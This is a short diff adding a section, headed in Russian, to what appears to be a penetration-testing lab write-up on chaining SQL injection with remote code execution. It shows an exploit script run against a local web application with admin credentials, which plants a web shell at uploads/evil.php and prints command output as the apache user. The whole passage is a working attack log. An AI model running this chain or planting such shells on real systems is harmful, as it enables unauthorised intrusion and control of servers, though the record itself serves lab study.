@@ -1,0 +1,11 @@
+=== 5.2 — SQL-инъекция + RCE ===
+
+$ python3 exploit.py -url http://localhost:10011 -usr Admin -pwd ipamadmin -cmd 'id'
+[*] Logging in as Admin...
+[+] Login successful!
+[*] Exploiting SQL injection...
+[+] Shell at http://localhost:10011/uploads/evil.php?cmd=CMD
+
+[+] Output:
+uid=100(apache) gid=101(apache) groups=82(www-data),101(apache),101(apache)
+
